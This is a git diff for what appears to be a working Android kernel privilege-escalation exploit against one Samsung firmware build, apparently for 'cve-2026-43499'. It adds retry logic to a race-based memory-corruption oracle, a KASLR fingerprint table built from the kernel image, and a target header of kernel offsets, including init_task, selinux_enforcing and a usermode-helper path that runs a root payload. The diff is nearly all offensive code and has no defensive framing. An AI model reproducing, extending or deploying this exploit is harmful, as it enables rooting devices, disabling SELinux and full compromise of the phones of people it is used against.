@@ -1,0 +1,604 @@
+diff --git a/src/common.h b/src/common.h
+index 44e93ac..378f4d9 100644
+--- a/src/common.h
++++ b/src/common.h
+@@ -399,6 +399,7 @@ void app_publish_p0_offset(uintptr_t offset);
+ void app_publish_slide_ready(void);
+ void app_publish_p0_dirty(void);
+ void app_publish_writer_started(void);
++void app_publish_p0_clean(void);
+ int select_slide_payload_slot(uintptr_t offset);
+ int select_slide_payload_index(size_t index);
+ #if defined(APP_PHYS_P0_ORACLE) && APP_PHYS_P0_ORACLE
+@@ -473,6 +474,7 @@ int verify_p0_pipe_data_page(uintptr_t target, uint64_t expected);
+ uintptr_t scan_p0_pipe_oracle(void);
+ #if defined(APP_PHYS_VIRTUAL_BASE_ORACLE) && APP_PHYS_VIRTUAL_BASE_ORACLE
+ uint64_t scan_p0_virtual_base_pointer(void);
++int slide_leak_virtual_base(uintptr_t physical_offset);
+ #endif
+ int restore_p0_oracle_pages(int fd);
+ int run_p0_pipe_oracle_diagnostic(int fd);
+diff --git a/src/main.c b/src/main.c
+index e5d0c84..0314c4c 100644
+--- a/src/main.c
++++ b/src/main.c
+@@ -446,6 +446,14 @@ int run_exploit(int argc, char **argv) {
+     pr_error("slide kaslr leak failed\n");
+     return 1;
+   }
++#if defined(APP_PAYLOAD) && APP_PAYLOAD && \
++    defined(APP_PHYS_VIRTUAL_BASE_ORACLE) && APP_PHYS_VIRTUAL_BASE_ORACLE
++  if (!data_addr_canonical &&
++      !slide_leak_virtual_base(slide_p0_offset)) {
++    pr_error("slide virtual base leak failed\n");
++    return 1;
++  }
++#endif
+   if (getenv("SLIDE_ONLY") || getenv("P0_ONLY")) {
+     pr_success("slide-only done base=%016zx slide=%016zx p0_offset=%08zx\n",
+                kaslr_base, kaslr_slide, slide_p0_offset);
+diff --git a/src/preload.c b/src/preload.c
+index 4074ee1..a0432bb 100644
+--- a/src/preload.c
++++ b/src/preload.c
+@@ -22,6 +22,7 @@ struct app_p0_shared_state {
+   atomic_int slide_ready;
+   atomic_int p0_ready;
+   atomic_int writer_started;
++  atomic_int recovered;
+   _Atomic uintptr_t offset;
+   _Atomic uintptr_t gate_page_struct;
+   _Atomic uintptr_t probe_page_struct;
+@@ -61,6 +62,16 @@ void app_publish_writer_started(void) {
+   }
+ }
+ 
++/* All oracle pages were read back and verified restored, and no gate hit left
++ * state behind: a later attempt in this boot may safely run again. */
++void app_publish_p0_clean(void) {
++  if (app_p0_state) {
++    atomic_store(&app_p0_state->dirty, 0);
++    atomic_store(&app_p0_state->writer_started, 0);
++    atomic_store(&app_p0_state->recovered, 1);
++  }
++}
++
+ #endif
+ 
+ static int env_int(const char *name, int fallback, int min, int max) {
+@@ -234,7 +245,9 @@ __attribute__((constructor)) static void load(void) {
+     }
+ 
+ #if defined(APP_PAYLOAD) && defined(SLIDE_P0_OFFSET_CANDIDATES)
+-    if (atomic_load(&app_p0_state->writer_started)) {
++    if (atomic_load(&app_p0_state->writer_started) &&
++        !(atomic_load(&app_p0_state->recovered) &&
++          !atomic_load(&app_p0_state->dirty))) {
+       pr_error("stack writer ran; refusing retry on this boot\n");
+       break;
+     }
+diff --git a/src/slide_app.c b/src/slide_app.c
+index b7b871c..b2bd464 100644
+--- a/src/slide_app.c
++++ b/src/slide_app.c
+@@ -179,7 +179,8 @@ static atomic_int slide_pselect_last_errno;
+ static atomic_uint_fast64_t slide_pselect_last_elapsed_usec;
+ #endif
+ #if (defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION) || \
+-    (defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE)
++    (defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE) || \
++    (defined(SLIDE_SYNC_PSELECT_SYSCALL) && SLIDE_SYNC_PSELECT_SYSCALL)
+ static atomic_uint_fast64_t slide_pselect_started_ns;
+ #endif
+ #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
+@@ -1050,7 +1051,8 @@ static void slide_reset_consume_state(void) {
+   atomic_store(&slide_pselect_last_elapsed_usec, 0);
+ #endif
+ #if (defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION) || \
+-    (defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE)
++    (defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE) || \
++    (defined(SLIDE_SYNC_PSELECT_SYSCALL) && SLIDE_SYNC_PSELECT_SYSCALL)
+   atomic_store(&slide_pselect_started_ns, 0);
+ #endif
+ }
+@@ -1141,7 +1143,8 @@ RMG_RACE_INLINE void slide_pselect_stack_copy(void) {
+ #endif
+   size_t pselect_started = gettime_ns();
+ #if (defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION) || \
+-    (defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE)
++    (defined(APP_S928_STABLE_RACE) && APP_S928_STABLE_RACE) || \
++    (defined(SLIDE_SYNC_PSELECT_SYSCALL) && SLIDE_SYNC_PSELECT_SYSCALL)
+   atomic_store(&slide_pselect_started_ns, pselect_started);
+ #endif
+   for (int index = 0; index < slide_route_syscall_pad; index++) {
+@@ -1686,7 +1689,8 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
+       continue;
+     }
+ 
+-#if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
++#if (defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION) || \
++    (defined(SLIDE_SYNC_PSELECT_SYSCALL) && SLIDE_SYNC_PSELECT_SYSCALL)
+     int tid = atomic_load(&slide_waiter_tid);
+ #if defined(SLIDE_SYNC_PSELECT_SYSCALL) && SLIDE_SYNC_PSELECT_SYSCALL
+     int ready_ok = -1;
+@@ -2245,6 +2249,11 @@ static int slide_restore_physical_oracle(void) {
+           "gate_page=%016zx probe_page=%016zx\n",
+           gate_restored, probe_restored,
+           p0_gate_page_struct, p0_probe_page_struct);
++  if (gate_restored && probe_restored) {
++    /* Both oracle pages were re-written and read back; let the supervisor
++     * retry in this boot instead of refusing every later attempt. */
++    app_publish_p0_clean();
++  }
+   return gate_restored && probe_restored;
+ }
+ 
+@@ -2588,7 +2597,7 @@ static int slide_leak_physical_base(void) {
+ }
+ 
+ #if defined(APP_PHYS_VIRTUAL_BASE_ORACLE) && APP_PHYS_VIRTUAL_BASE_ORACLE
+-static int slide_leak_virtual_base(uintptr_t physical_offset) {
++int slide_leak_virtual_base(uintptr_t physical_offset) {
+   size_t started = gettime_ns();
+   uint64_t ashmem_fops = 0;
+   int gate_result = 0;
+@@ -2598,28 +2607,48 @@ static int slide_leak_virtual_base(uintptr_t physical_offset) {
+   slide_p0_offset = physical_offset;
+   p0_virtual_base_probe = 1;
+ 
+-  if (!prepare_p0_pipe_oracle()) {
+-    pr_error("p0 virtual pipe preparation failed\n");
+-    goto out;
+-  }
+-  page_base = prepare_good_kernel_page(PAGE_PAYLOAD_SLIDE);
+-  if (!page_base) {
+-    goto out;
+-  }
+-  /* Any attempted rt_mutex write makes this supervisor attempt non-retryable. */
+-  app_publish_p0_dirty();
+-  if (!slide_trigger_physical_slot(P0_ORACLE_GATE_SLOT)) {
+-    pr_error("p0 virtual pipe gate trigger failed\n");
+-    goto out;
+-  }
+-  gate_result = verify_p0_pipe_oracle_gate();
+-  if (gate_result != 1) {
+-    pr_error("p0 virtual pipe reclaim gate=%d\n", gate_result);
+-    if (gate_result != 0) {
++  /* A missed gate trigger (window=0, hits=0 changed=0) does not touch kernel
++   * memory, so it is retried here: release this attempt's pipes (otherwise the
++   * second prepare hits pipe-user-pages-soft and F_SETPIPE_SZ fails) and draw
++   * a fresh page. Only a real gate hit marks the oracle dirty. */
++  int gate_attempts = 8;
++  for (int attempt = 1; attempt <= gate_attempts; attempt++) {
++    reset_pipe_attempt();
++    if (!prepare_p0_pipe_oracle()) {
++      pr_error("p0 virtual pipe preparation failed attempt=%d/%d\n",
++               attempt, gate_attempts);
++      goto out;
++    }
++    page_base = prepare_good_kernel_page(PAGE_PAYLOAD_SLIDE);
++    if (!page_base) {
++      pr_warning("p0 virtual page unavailable attempt=%d/%d\n",
++                 attempt, gate_attempts);
++      continue;
++    }
++    if (!slide_trigger_physical_slot(P0_ORACLE_GATE_SLOT)) {
++      pr_error("p0 virtual pipe gate trigger failed attempt=%d/%d\n",
++               attempt, gate_attempts);
++      continue;
++    }
++    gate_result = verify_p0_pipe_oracle_gate();
++    if (gate_result == 1) {
++      break;
++    }
++    if (gate_result < 0) {
++      pr_error("p0 virtual pipe reclaim gate changed pages attempt=%d/%d\n",
++               attempt, gate_attempts);
+       restore_needed = 1;
++      goto out;
+     }
++    pr_warning("p0 virtual pipe reclaim miss attempt=%d/%d\n",
++               attempt, gate_attempts);
++  }
++  if (gate_result != 1) {
++    pr_error("p0 virtual pipe gate never hit attempts=%d\n", gate_attempts);
+     goto out;
+   }
++  /* A successful rt_mutex write makes this supervisor attempt non-retryable. */
++  app_publish_p0_dirty();
+   restore_needed = 1;
+   if (!slide_trigger_physical_slot(P0_ORACLE_PROBE_SLOT)) {
+     goto out;
+@@ -2634,6 +2663,7 @@ out:
+   if (!restore_ok || ashmem_fops <= ASHMEM_FOPS_OFF) {
+     return 0;
+   }
++  app_publish_p0_clean();
+ 
+   uint64_t base = ashmem_fops - ASHMEM_FOPS_OFF;
+   if (base > UINT64_MAX - ASHMEM_FOPS_OFF ||
+diff --git a/src/targets/q7q-F966BXXS9AZC8/p0_fingerprint.h b/src/targets/q7q-F966BXXS9AZC8/p0_fingerprint.h
+new file mode 100644
+index 0000000..45e997d
+--- /dev/null
++++ b/src/targets/q7q-F966BXXS9AZC8/p0_fingerprint.h
+@@ -0,0 +1,148 @@
++// Generated from the exact raw Image.
++// Each row maps actual slide to Image[0x1f0000 - slide].
++#ifndef P0_FINGERPRINT_H
++#define P0_FINGERPRINT_H
++
++#define P0_FINGERPRINT_WORDS 8
++
++static const uint16_t p0_fingerprint_offsets[P0_FINGERPRINT_WORDS] = {
++  0x000, 0x200, 0x400, 0x600, 0x800, 0xa00, 0xc00, 0xe00,
++};
++
++struct p0_fingerprint {
++  uintptr_t slide;
++  uint64_t words[P0_FINGERPRINT_WORDS];
++};
++
++static const struct p0_fingerprint p0_fingerprints[] = {
++  { 0x000000ULL, { 0xaa1303e152800049ULL, 0x91000000f00103a0ULL,
++    0x5100050834000208ULL, 0xa94267faa9435ff8ULL,
++    0x17ffffa79400332cULL, 0xf940068897ffed08ULL,
++    0xaa0003f3910003fdULL, 0x910003fda9014ff4ULL } },
++  { 0x010000ULL, { 0xd001104014000005ULL, 0x943a9857f941d901ULL,
++    0xaa1403e09133c063ULL, 0x943a97ef52803602ULL,
++    0x910102a097ffff76ULL, 0xf943a708a9512aa9ULL,
++    0x2a1603e0540001e1ULL, 0x943b5b7baa0903e0ULL } },
++  { 0x020000ULL, { 0x54000420eb14003fULL, 0x6b08013fb9401108ULL,
++    0xb9400aa8b90032c8ULL, 0xb94006c8f9446f36ULL,
++    0xaa1703e2aa1f03e1ULL, 0xb9401268f90006a8ULL,
++    0x7100151f51000408ULL, 0xb40008a094050ffaULL } },
++  { 0x030000ULL, { 0x540000616b09011fULL, 0xf9400aa897ffb4b7ULL,
++    0xf90003fff90007e8ULL, 0x97fe9d3997fe9d3aULL,
++    0xb000a708721d011fULL, 0xf9400ae854fff820ULL,
++    0x910023e097ffc8aeULL, 0x54fffe8d7100011fULL } },
++  { 0x040000ULL, { 0xa8c17bfd97fc8dffULL, 0xaa1403e1aa1303e0ULL,
++    0xeb00003f540002e0ULL, 0x1a9f07e82b0a011fULL,
++    0xd538d08ab900110aULL, 0x52800021d65f03c0ULL,
++    0xf9408d41f9408c00ULL, 0x17ffffe7d105a129ULL } },
++  { 0x050000ULL, { 0x7297e551b85fc110ULL, 0x540000816b08015fULL,
++    0xd53cd048d53cd049ULL, 0xf9004d0b54ffff42ULL,
++    0xd65f03c0d50323bfULL, 0x910082a0b40001e0ULL,
++    0xf280002aa943b26bULL, 0xa943926394095bcbULL } },
++  { 0x060000ULL, { 0xf2d374abd341fd4aULL, 0xf00112a1f00112a0ULL,
++    0xa9033a6fb9494809ULL, 0x54000201eb08013fULL,
++    0xf904e101f00112a8ULL, 0xf9400274912f8273ULL,
++    0x6b0a013fb9002269ULL, 0x17ffffb6b9004e7fULL } },
++  { 0x070000ULL, { 0x7100051f12000d08ULL, 0xf9400a6814000007ULL,
++    0xeb1c02df1a9912b9ULL, 0x97ffff51aa1f03e3ULL,
++    0xb90002682a1f03e8ULL, 0xf940010934000255ULL,
++    0xa9024ff4f9000bf5ULL, 0xf942daa8b40000c8ULL } },
++  { 0x080000ULL, { 0x340000883949c268ULL, 0xf94013e02a1f03faULL,
++    0x910003e834000268ULL, 0xf9405668d5033bbfULL,
++    0x9138614ad001024aULL, 0xd53cd048d53cd048ULL,
++    0xd53cd048d53cd048ULL, 0xd65f03c03901c008ULL } },
++  { 0x090000ULL, { 0xb900126811000508ULL, 0xb40000e9f9404529ULL,
++    0x2a1301081a9f17e8ULL, 0x3943e2e8360000c8ULL,
++    0xf00107cb90011168ULL, 0xd343fd099138614aULL,
++    0xf905e90991000d29ULL, 0x943dabd7aa1303e0ULL } },
++  { 0x0a0000ULL, { 0x12800028b5ffff80ULL, 0xa94257f6f9400bf7ULL,
++    0xaa1303e012000305ULL, 0x943d449c91034100ULL,
++    0xa9424ff42a1f03e0ULL, 0xb85fc110aa1303e1ULL,
++    0x2a1403f4b4000740ULL, 0x2a1f03e2aa1303e0ULL } },
++  { 0x0b0000ULL, { 0xd50323bfa8c47bfdULL, 0x3700043aaa1603fbULL,
++    0x94000781b9001bf5ULL, 0xf943e720aa0003f7ULL,
++    0x880b7d2a4b08014aULL, 0x943d9d0a52800281ULL,
++    0x943e0710b5ffeec8ULL, 0xd53b4228d503201fULL } },
++  { 0x0c0000ULL, { 0x9128bc00d000ae20ULL, 0x94219e9d9402a9b1ULL,
++    0x728ce191b85fc110ULL, 0x97fff6ca2a0003f4ULL,
++    0x9100c3ffa9417bfdULL, 0xd63f0100d4304500ULL,
++    0x2a0003f397ffeec3ULL, 0x9111b842f000aa62ULL } },
++  { 0x0d0000ULL, { 0xa9027bfdd10183ffULL, 0xd34bfda9d34bfdc6ULL,
++    0x29061be16b0101e1ULL, 0x14000024528e0007ULL,
++    0xa94357f6a9444ff4ULL, 0x8b08092aaa1303f5ULL,
++    0x54000069eb14001fULL, 0xf9000440540000a0ULL } },
++  { 0x0e0000ULL, { 0x5280002914000022ULL, 0x7100811fb9402a68ULL,
++    0xb94a3008f828313fULL, 0xf9414e88340000a8ULL,
++    0xb4000068f9413688ULL, 0x9133e400f000a9c0ULL,
++    0x97fffad2aa1403e1ULL, 0x912b2129f0010449ULL } },
++  { 0x0f0000ULL, { 0x910033e3910043e2ULL, 0x5281b8019000b088ULL,
++    0xb94ad2a9f945b6a8ULL, 0xb940c6a8943f2dd8ULL,
++    0x910f429490010734ULL, 0x91000748f1007f5fULL,
++    0x794ba2c8d503201fULL, 0x9a9bc12af100093fULL } },
++  { 0x100000ULL, { 0x5280026b5281416aULL, 0xf94005082a1303e2ULL,
++    0xd503201fd63f0100ULL, 0xf11ffd3ff9400d09ULL,
++    0xb00113b791386318ULL, 0xb9000a6852800088ULL,
++    0x340001e8aa0003e2ULL, 0xeb09011ff85f83a9ULL } },
++  { 0x110000ULL, { 0xc80bfd28c85f7d2aULL, 0xa94257f6f9400bf7ULL,
++    0xf9400288f9438274ULL, 0xb27a0108c85f7e68ULL,
++    0xb9404668943fadafULL, 0xeb1802dff9400316ULL,
++    0x5281b801128005eaULL, 0x52800041aa1603e0ULL } },
++  { 0x120000ULL, { 0x940006c6d5384100ULL, 0xf900266b8b0b018bULL,
++    0xd50323bf910303ffULL, 0xb5005f48aa090108ULL,
++    0xb7f803c0941d13e4ULL, 0xf941f909f941f90aULL,
++    0xaa1903e0b4000519ULL, 0x910242f8d503201fULL } },
++  { 0x130000ULL, { 0xb90023e8d360fd0bULL, 0xd50343dfd53b4229ULL,
++    0xb737ef68f9433108ULL, 0xd65f03c0d50323bfULL,
++    0x3100041f940d52f2ULL, 0xf9431108d5384108ULL,
++    0x17ffffc517ffffb7ULL, 0xaa1403e034000060ULL } },
++  { 0x140000ULL, { 0x340002a02a1f03f4ULL, 0xb9002a6aa940b7ecULL,
++    0xd503201fd503201fULL, 0x9440082f910d6800ULL,
++    0x9ad3210853067e69ULL, 0xd503233f81d6dfafULL,
++    0xd001084ad538d088ULL, 0xeb09011ff85f83a9ULL } },
++  { 0x150000ULL, { 0x90008411a942b3ebULL, 0x4e28694a4e284b8aULL,
++    0x4c40a9844e286908ULL, 0xf9400b48387c6916ULL,
++    0x94000009aa1303e0ULL, 0x6e2d1f5a6e251f39ULL,
++    0x6e0240594ef8e252ULL, 0x6e3c1ed60efae33bULL } },
++  { 0x160000ULL, { 0xd5385629f903fe69ULL, 0x51000929d53002aaULL,
++    0xd53003c8f900d008ULL, 0xd5100ce9f940b009ULL,
++    0x14000033d51c1108ULL, 0x9440aa53d65f03c0ULL,
++    0xf9449e6992f4000aULL, 0xd51c1128f944dc08ULL } },
++  { 0x170000ULL, { 0x1b334b779440ecd4ULL, 0xf90007e8f9431108ULL,
++    0x5280003c912216d6ULL, 0x394152c9b9402668ULL,
++    0x531d1837d5384109ULL, 0xa9bc7bfdd503233fULL,
++    0xa90357f6f90013f7ULL, 0xa9417bfda94357f6ULL } },
++  { 0x180000ULL, { 0x910003fda9014ff4ULL, 0xd65f03c0d50323bfULL,
++    0x1400000f940069b2ULL, 0xf2400d1f1a9f97e9ULL,
++    0x394040291400000fULL, 0xaa1403e097fffb44ULL,
++    0x2a1403e0910003e1ULL, 0x9ac8252bf940066aULL } },
++  { 0x190000ULL, { 0xa94257f6f9400bf7ULL, 0xd5182008d518202bULL,
++    0x91002129b0010949ULL, 0xd538424a54000120ULL,
++    0xb000e91592800014ULL, 0x17fff13617fff133ULL,
++    0x910083fda9034ff4ULL, 0x940acff952800502ULL } },
++  { 0x1a0000ULL, { 0x540004ca6b08013fULL, 0xeb02031f91002382ULL,
++    0x5280030bb94002c8ULL, 0x910003e0b88086a2ULL,
++    0x94001b9ab40000e0ULL, 0x2a1f03f334000068ULL,
++    0xd000af41a9030be1ULL, 0x880a7ea911000509ULL } },
++  { 0x1b0000ULL, { 0xd2e00402910003fdULL, 0x9274ad088a2a0d29ULL,
++    0x12000100f90017e8ULL, 0x3730006a8b081828ULL,
++    0xaa0b01539140054aULL, 0xd101c3ffd503233fULL,
++    0x5100050891400529ULL, 0x35ffffcac80a7e69ULL } },
++  { 0x1c0000ULL, { 0xf940026837280088ULL, 0xf9400670d50343dfULL,
++    0x17fffc41128001a9ULL, 0x17fffe00b737c16aULL,
++    0xf940076ad50343dfULL, 0xd503233f17ffffabULL,
++    0xd538202cd50343dfULL, 0x8a8a218ad378dd8aULL } },
++  { 0x1d0000ULL, { 0xf9401be934fffa89ULL, 0x17fffe7eb737d128ULL,
++    0x140000f72a0003e8ULL, 0xb2400108f9494688ULL,
++    0xf943314af0011ceaULL, 0xf94013e8940aa384ULL,
++    0x36d00069aa0e03e8ULL, 0xf9446a88d5033bbfULL } },
++  { 0x1e0000ULL, { 0xd503233ff3576a22ULL, 0x17ffffdad5033fdfULL,
++    0x0000000000000000ULL, 0x0000000000000000ULL,
++    0x8b2063ffd10543ffULL, 0x8b2063ffd10543ffULL,
++    0xd53bd07e14000003ULL, 0xaa1f03fe14000002ULL } },
++  { 0x1f0000ULL, { 0x14762019fa405a4dULL, 0xd503201fd503201fULL,
++    0xd503201fd503201fULL, 0xd503201fd503201fULL,
++    0xd503201fd503201fULL, 0xd503201fd503201fULL,
++    0xd503201fd503201fULL, 0xd503201fd503201fULL } },
++};
++
++#endif
+diff --git a/src/targets/q7q-F966BXXS9AZC8/target.h b/src/targets/q7q-F966BXXS9AZC8/target.h
+new file mode 100644
+index 0000000..2ec915d
+--- /dev/null
++++ b/src/targets/q7q-F966BXXS9AZC8/target.h
+@@ -0,0 +1,211 @@
++#ifndef OFFSET_H
++#define OFFSET_H
++
++#if defined(APP_PAYLOAD) && APP_PAYLOAD
++#define BUILD_VARIANT_LABEL "q7q-F966BXXS9AZC8-app-physical-p0-oracle"
++#define APP_PHYS_P0_ORACLE 1
++#define APP_PHYS_VIRTUAL_BASE_ORACLE 1
++#define KIMAGE_VIRTUAL_BASE_MIN 0xffffffd080000000ULL
++#define KIMAGE_VIRTUAL_BASE_MAX 0xfffffff07fe00000ULL
++#else
++#define BUILD_VARIANT_LABEL "q7q-F966BXXS9AZC8-root-umh"
++#endif
++#ifndef BUILD_FINGERPRINT
++#define BUILD_FINGERPRINT "samsung/q7qxxx/q7q:16/BP2A.250605.031.A3/F966BXXS9AZC8_OXM9AZC8:user/release-keys"
++#endif
++
++#define KMALLOC_CGROUP_TYPE 2
++#define KMALLOC_CACHE_TYPES 3
++
++#define KIMAGE_TEXT_BASE 0xffffffc080000000ULL
++#define P0_PAGE_OFFSET 0xffffff8000000000ULL
++#define P0_PHYS_OFFSET 0x80000000ULL
++#define P0_KERNEL_PHYS_LOAD 0xa8000000ULL
++#define SKB_DATA_DELTA (-0xe80LL)
++#define SLIDE_FAKE_WAITER_PRIO 0
++#define SLIDE_WAITER_WAKE_STATE 0
++#define SLIDE_LOCK_OWNER_VALUE 1ULL
++#define SLIDE_USE_FAKE_TASK 1
++#define SLIDE_TRACEFS_WORKER_CALLER_OFF 0x000dac80ULL
++#define SLIDE_P0_OFFSET_CANDIDATES \
++  0x150000ULL, 0x100000ULL, 0x130000ULL, 0x090000ULL, \
++  0x1c0000ULL, 0x180000ULL, 0x050000ULL, 0x1a0000ULL, \
++  0x160000ULL, 0x0e0000ULL, 0x1e0000ULL, 0x000000ULL, \
++  0x010000ULL, 0x020000ULL, 0x030000ULL, 0x040000ULL, \
++  0x060000ULL, 0x070000ULL, 0x080000ULL, 0x0a0000ULL, \
++  0x0c0000ULL, 0x0d0000ULL, 0x0f0000ULL, 0x110000ULL, \
++  0x120000ULL, 0x0b0000ULL, 0x170000ULL, 0x140000ULL, \
++  0x190000ULL, 0x1b0000ULL, 0x1d0000ULL, 0x1f0000ULL
++#define SLIDE_MAX_ATTEMPTS 32
++#if defined(APP_PAYLOAD) && APP_PAYLOAD
++#define ROUTE_WAIT_SECONDS 8
++#define PSELECT_ENTER_DELAY_USEC 50000
++#define SLIDE_PSELECT_TIMEOUT_NSEC 500000000L
++#define SLIDE_SYNC_PSELECT_SYSCALL 1
++#define SLIDE_GUARD_PSELECT_SYSCALL 1
++#define SLIDE_PSELECT_READY_TIMEOUT_USEC 20000
++#define SLIDE_PSELECT_RECHECK_TIMEOUT_USEC 20000
++#define SLIDE_PSELECT_WCHAN_CONFIRMATIONS 3
++#define APP_ACCEPT_SCHED_TRIGGER 1
++#define APP_PSELECT_POST_GUARD_AGE_CHECK 1
++#define APP_PSELECT_TRIGGER_MAX_AGE_USEC 150000
++#define SLIDE_KSNITCH_APPENDED_FUTEXES 2048
++#define SLIDE_KSNITCH_REPEAT_MEASUREMENT 64
++#define SLIDE_KSNITCH_AVERAGE 8
++#define SLIDE_BANK_SLOTS 4
++#define SLIDE_BANK_TASK_OFF 0x1000
++#define SLIDE_BANK_TASK_STRIDE 0x1c0
++#define SLIDE_BANK_LOCK_OFF 0x5200
++#define SLIDE_BANK_SLOT_STRIDE 0x100
++#define SLIDE_BANK_WAITER_OFF 0x40
++#define P0_ORACLE_GATE_SLOT 0
++#define P0_ORACLE_PROBE_SLOT 1
++#define P0_ORACLE_GATE_RESTORE_SLOT 2
++#define P0_ORACLE_PROBE_RESTORE_SLOT 3
++#define P0_ORACLE_GATE_PAGE_OFF 0x0e80
++#define P0_ORACLE_GATE_OBJECT_INDEX 1
++#define P0_ORACLE_PROBE_OFFSET 0x1f0000ULL
++#define SLIDE_VIRTUAL_BASE_DELAY_USEC 25000
++#define P0_FINGERPRINT_HEADER \
++  "targets/q7q-F966BXXS9AZC8/p0_fingerprint.h"
++#endif
++#define KERNELSNITCH_IDENTITY_START 0xffffff8000000000ULL
++#define KERNELSNITCH_IDENTITY_END 0xffffff9000000000ULL
++#define DIRECT_MAP_BASE 0xffffff8000000000ULL
++#define DIRECT_MAP_END 0xffffff9000000000ULL
++#define VMEMMAP_START 0xfffffffe00000000ULL
++#define ASHMEM_MISC_FOPS_OFF 0x0232cd70ULL
++#define ASHMEM_FOPS_OFF 0x01379928ULL
++#define ASHMEM_IOCTL_OFF 0x00cefa04ULL
++#define ASHMEM_COMPAT_IOCTL_OFF 0x00cf00c0ULL
++#define ASHMEM_MMAP_OFF 0x00cf0114ULL
++#define ASHMEM_OPEN_OFF 0x00cf0334ULL
++#define ASHMEM_RELEASE_OFF 0x00cf03bcULL
++#define ASHMEM_SHOW_FDINFO_OFF 0x00cf0448ULL
++#define CONFIGFS_READ_ITER_OFF 0x00488bc8ULL
++#define CONFIGFS_BIN_WRITE_ITER_OFF 0x004890f4ULL
++#define COPY_SPLICE_READ_OFF 0x0040b1c0ULL
++#define NOOP_LLSEEK_OFF 0x003be1e0ULL
++#define INIT_TASK_OFF 0x021ce4c0ULL
++#define ROOT_TASK_GROUP_OFF 0x023c3d80ULL
++#define SELINUX_ENFORCING_OFF 0x02406360ULL
++#define KMALLOC_CACHES_OFF 0x01710e50ULL
++#define ANON_PIPE_BUF_OPS_OFF 0x011cc4c8ULL
++
++#define ASHMEM_MISC_FOPS (KIMAGE_TEXT_BASE + ASHMEM_MISC_FOPS_OFF)
++#define ASHMEM_FOPS (KIMAGE_TEXT_BASE + ASHMEM_FOPS_OFF)
++#define ASHMEM_IOCTL (KIMAGE_TEXT_BASE + ASHMEM_IOCTL_OFF)
++#define ASHMEM_COMPAT_IOCTL (KIMAGE_TEXT_BASE + ASHMEM_COMPAT_IOCTL_OFF)
++#define ASHMEM_MMAP (KIMAGE_TEXT_BASE + ASHMEM_MMAP_OFF)
++#define ASHMEM_OPEN (KIMAGE_TEXT_BASE + ASHMEM_OPEN_OFF)
++#define ASHMEM_RELEASE (KIMAGE_TEXT_BASE + ASHMEM_RELEASE_OFF)
++#define ASHMEM_SHOW_FDINFO (KIMAGE_TEXT_BASE + ASHMEM_SHOW_FDINFO_OFF)
++#define CONFIGFS_READ_ITER (KIMAGE_TEXT_BASE + CONFIGFS_READ_ITER_OFF)
++#define CONFIGFS_BIN_WRITE_ITER (KIMAGE_TEXT_BASE + CONFIGFS_BIN_WRITE_ITER_OFF)
++#define COPY_SPLICE_READ (KIMAGE_TEXT_BASE + COPY_SPLICE_READ_OFF)
++#define NOOP_LLSEEK (KIMAGE_TEXT_BASE + NOOP_LLSEEK_OFF)
++#define INIT_TASK (KIMAGE_TEXT_BASE + INIT_TASK_OFF)
++#define ROOT_TASK_GROUP (KIMAGE_TEXT_BASE + ROOT_TASK_GROUP_OFF)
++#define SELINUX_ENFORCING (KIMAGE_TEXT_BASE + SELINUX_ENFORCING_OFF)
++#define KMALLOC_CACHES (KIMAGE_TEXT_BASE + KMALLOC_CACHES_OFF)
++#define ANON_PIPE_BUF_OPS (KIMAGE_TEXT_BASE + ANON_PIPE_BUF_OPS_OFF)
++#define ROOT_UMH_PATH "/data/local/tmp/cve-2026-43499-root"
++#define CALL_USERMODEHELPER_EXEC_WORK_OFF 0x000d2394ULL
++#define SYSTEM_UNBOUND_WQ_OFF 0x021bae60ULL
++#define CALL_USERMODEHELPER_EXEC_WORK \
++  (KIMAGE_TEXT_BASE + CALL_USERMODEHELPER_EXEC_WORK_OFF)
++#define SYSTEM_UNBOUND_WQ (KIMAGE_TEXT_BASE + SYSTEM_UNBOUND_WQ_OFF)
++#define ROOT_UMH_WORK_OFF 0x6000
++#define ROOT_UMH_DATA_OFF 0x6200
++
++#define SLIDE_NFULNL_LOGGER_NAME_OFF 0x016a017cULL
++#define SLIDE_NFULNL_LOGGER_OBJECT_OFF 0x021c2278ULL
++#define SLIDE_RB_PARENT_TYPE_RESTORE 1ULL
++#define SLIDE_RANDOM_TABLE_BOOT_ID_DATA_PTR_OFF 0x022ea158ULL
++#define SLIDE_INIT_TASK_OFF INIT_TASK_OFF
++#define SLIDE_ROOT_TASK_GROUP_OFF ROOT_TASK_GROUP_OFF
++#define SLIDE_SYSCTL_BOOTID_OFF 0x024a83f8ULL
++
++#define SLIDE_NFULNL_LOGGER_NAME_IMAGE \
++  (KIMAGE_TEXT_BASE + SLIDE_NFULNL_LOGGER_NAME_OFF)
++#define SLIDE_NFULNL_LOGGER_OBJECT_IMAGE \
++  (KIMAGE_TEXT_BASE + SLIDE_NFULNL_LOGGER_OBJECT_OFF)
++#define SLIDE_RANDOM_TABLE_BOOT_ID_DATA_PTR_IMAGE \
++  (KIMAGE_TEXT_BASE + SLIDE_RANDOM_TABLE_BOOT_ID_DATA_PTR_OFF)
++#define SLIDE_INIT_TASK_IMAGE (KIMAGE_TEXT_BASE + SLIDE_INIT_TASK_OFF)
++#define SLIDE_ROOT_TASK_GROUP_IMAGE \
++  (KIMAGE_TEXT_BASE + SLIDE_ROOT_TASK_GROUP_OFF)
++#define SLIDE_SYSCTL_BOOTID_IMAGE \
++  (KIMAGE_TEXT_BASE + SLIDE_SYSCTL_BOOTID_OFF)
++
++#define LOCK_OFF 0x2210
++#define W0_OFF 0x2350
++#define FOPS_OFF 0x2000
++#define SCRATCH_OFF 0x3000
++#define RIGHT_OFF 0x4440
++#define LEFT_OFF 0x5550
++#define FAKE_TASK_OFF 0x3200
++
++#define FAKE_WAITER_TREE_PRIO_OFF 0x18
